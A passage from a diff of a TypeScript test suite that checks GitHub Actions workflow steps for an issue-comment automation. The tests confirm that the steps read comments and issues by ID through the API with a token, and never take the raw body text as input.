++   * The `/stop` step above is the exception that proves the rule: it DELETES the comment it
++   * was handed, so there is nothing left to read back afterwards and the text has to travel
++   * with the step (#297).
++   */
++  test("the entry parses and resolves from the thread, by the payload's pointer", () => {
++    const parse = stepsIn("atomaton-manual-comment.yml", "parse").find((candidate) =>
++      scriptsOf(candidate).includes("parse-comment-command.ts"),
++    );
++    expect(parse, "the parse step must exist").toBeDefined();
++    expect(parse?.env?.ATOMATON_COMMENT_ID ?? "", "the payload names the comment to read").toContain(
++      "github.event.comment.id",
++    );
++    expect(JSON.stringify(parse?.env ?? {}), "the payload's copy is not the input").not.toContain(
++      "github.event.comment.body",
++    );
++    expect(parse?.env?.GH_TOKEN ?? "", "the step reads the API, so it needs a token").not.toBe("");
++
++    const resolve = stepsIn("atomaton-entry.yml", "route").find((candidate) =>
++      scriptsOf(candidate).includes("resolve-entry-agent.ts"),
++    );
++    expect(resolve, "the resolve step must exist").toBeDefined();
++    expect(resolve?.env?.NUMBER ?? "", "the payload names the issue to read").toContain(
++      "github.event.issue.number",
++    );
++    expect(JSON.stringify(resolve?.env ?? {}), "the payload's copy is not the input").not.toContain(
++      "github.event.issue.body",
++    );
++    expect(resolve?.env?.GH_TOKEN ?? "", "the step reads the API, so it needs a token").not.toBe("");
++  });
++
+   /**
+    * A matrix job says which entry it is, and nothing else.
+    *
